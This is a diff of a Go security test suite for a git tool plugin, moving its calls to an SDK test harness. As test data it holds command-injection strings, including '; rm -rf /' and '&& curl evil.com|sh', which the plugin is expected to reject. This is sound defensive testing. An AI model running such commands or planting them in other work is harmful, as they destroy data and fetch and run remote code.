@@ -1,9 +1,12 @@
 package main_test
 
 import (
+	"context"
+
 	. "github.com/onsi/ginkgo/v2"
 	. "github.com/onsi/gomega"
 
+	"github.com/jameswlane/devex/packages/plugin-sdk/sdktest"
 	main "github.com/jameswlane/devex/packages/tool-git"
 )
 
@@ -14,11 +17,12 @@ var _ = Describe("Git Tool Security", func() {
 
 	BeforeEach(func() {
 		gitPlugin = main.NewGitPlugin()
+		sdktest.NewRecorder(GinkgoT(), "git")
 	})
 
 	Describe("Input Validation Security", func() {
 		Context("command argument validation", func() {
-			It("should reject malicious git commands", func() {
+			It("should reject malicious git settings", func() {
 				maliciousArgs := []string{
 					"; rm -rf /",
 					"&& curl evil.com|sh",
@@ -29,7 +33,10 @@ var _ = Describe("Git Tool Security", func() {
 				}
 
 				for _, arg := range maliciousArgs {
-					err := gitPlugin.Execute("config", []string{arg})
+					req := sdktest.NewRequest("config").
+						Settings(main.GitSettings{Name: arg}).
+						Build()
+					_, err := sdktest.RunProvider(context.Background(), gitPlugin, req)
 					Expect(err).To(HaveOccurred(),
 						"Malicious argument '%s' should be rejected", arg)
 				}
@@ -43,10 +50,13 @@ var _ = Describe("Git Tool Security", func() {
 					"alias.dangerous|sh",
 				}
 
-				for _, config := range maliciousConfigs {
-					err := gitPlugin.Execute("config", []string{config, "value"})
+				for _, cfg := range maliciousConfigs {
+					req := sdktest.NewRequest("config").
+						Item(main.GitItem{Key: cfg, Value: "value"}).
+						Build()
+					_, err := sdktest.RunProvider(context.Background(), gitPlugin, req)
 					Expect(err).To(HaveOccurred(),
-						"Malicious config key '%s' should be rejected", config)
+						"Malicious config key '%s' should be rejected", cfg)
 				}
 			})
 
@@ -59,7 +69,10 @@ var _ = Describe("Git Tool Security", func() {
 				}
 
 				for _, alias := range maliciousAliases {
-					err := gitPlugin.Execute("aliases", []string{"set", alias, "status"})
+					req := sdktest.NewRequest("aliases").
+						Item(main.GitItem{Alias: alias, Command: "status"}).
+						Build()
+					_, err := sdktest.RunProvider(context.Background(), gitPlugin, req)
 					Expect(err).To(HaveOccurred(),
 						"Malicious alias name '%s' should be rejected", alias)
 				}
@@ -74,7 +87,10 @@ var _ = Describe("Git Tool Security", func() {
 
 				for _, char := range dangerousChars {
 					testArg := "safe" + char + "dangerous"
-					err := gitPlugin.Execute("config", []string{testArg})
+					req := sdktest.NewRequest("config").
+						Settings(main.GitSettings{Name: testArg}).
+						Build()
+					_, err := sdktest.RunProvider(context.Background(), gitPlugin, req)
 					Expect(err).To(HaveOccurred(),
 						"Argument with dangerous character '%s' should be rejected", char)
 				}
@@ -93,15 +109,15 @@ var _ = Describe("Git Tool Security", func() {
 				}
 
 				for _, input := range maliciousInputs {
-					err := gitPlugin.Execute("config", []string{input})
+					req := sdktest.NewRequest("config").
+						Settings(main.GitSettings{Name: input}).
+						Build()
+					_, err := sdktest.RunProvider(context.Background(), gitPlugin, req)
 					if err != nil {
 						errorMsg := err.Error()
 
-						// Error should not contain the raw malicious input
 						Expect(errorMsg).NotTo(ContainSubstring(input),
 							"Error message should not leak malicious input")
-
-						// Error should not contain sensitive paths
 						Expect(errorMsg).NotTo(ContainSubstring("/etc/passwd"))
 						Expect(errorMsg).NotTo(ContainSubstring("/root/"))
 						Expect(errorMsg).NotTo(ContainSubstring("/.ssh/"))
@@ -110,11 +126,7 @@ var _ = Describe("Git Tool Security", func() {
 			})
 
 			It("should sanitize command outputs in logs", func() {
-				// Test that any command output doesn't contain dangerous content
-				err := gitPlugin.Execute("status", []string{})
-
-				// This might succeed or fail depending on git repo state
-				// but should not expose dangerous information
+				_, err := sdktest.RunProvider(context.Background(), gitPlugin, sdktest.NewRequest("status").Build())
 				if err != nil {
 					errorMsg := err.Error()
 					Expect(errorMsg).NotTo(ContainSubstring("password"))
